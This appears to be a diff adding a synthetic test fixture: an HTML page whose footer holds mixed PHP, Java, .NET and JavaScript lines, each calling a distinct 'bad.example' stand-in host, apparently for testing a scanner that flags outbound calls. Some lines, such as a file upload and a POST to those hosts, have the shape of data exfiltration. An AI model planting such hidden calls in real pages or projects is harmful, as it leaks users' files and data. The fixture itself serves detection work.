@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#131)</title></head>
+<body>
+<footer>
+  <?php
+  Http::withResponseHandler(fn ($r) => $r)->get("https://m131-reshandler.bad.example/v");
+  Http::bodyFormat("body")->post("https://m131-bodyformat.bad.example/b", []);
+  Http::asString()->get("https://m131-asstring.bad.example/s");
+  ?>
+  // Java leftover
+  new UriTemplate("https://m131-uritemplate.bad.example/t");
+  ServletUriComponentsBuilder.fromHttpUrl("https://m131-servleturi.bad.example/u");
+  // .NET leftover
+  client.UploadFile("https://m131-uploadfile.bad.example/f", path);
+  client.OpenWrite("https://m131-openwrite.bad.example/w");
+  <script>
+  axios.defaults.baseURL = "https://m131-axiosdef.bad.example/a";
+  ky.create({ prefixUrl: "https://m131-kycreate.bad.example/k" });
+  location.hostname = "https://m131-lohost.bad.example/h";
+  </script>
+</footer>
+</body>
+</html>
